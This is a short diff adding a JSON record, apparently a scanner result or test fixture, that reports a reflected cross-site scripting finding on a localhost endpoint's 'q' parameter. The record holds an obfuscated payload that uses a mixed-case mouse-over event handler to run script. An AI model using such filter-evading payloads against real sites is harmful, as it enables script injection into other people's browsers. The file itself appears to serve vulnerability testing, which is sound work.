@@ -1,0 +1,9 @@
+[
+    {
+        "url": "http://localhost:8888/xss/reflect",
+        "parameter": "q",
+        "payload": "<A%0aOnMOUseoVEr+=+a=prompt,a()%0dx//v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    }
+]
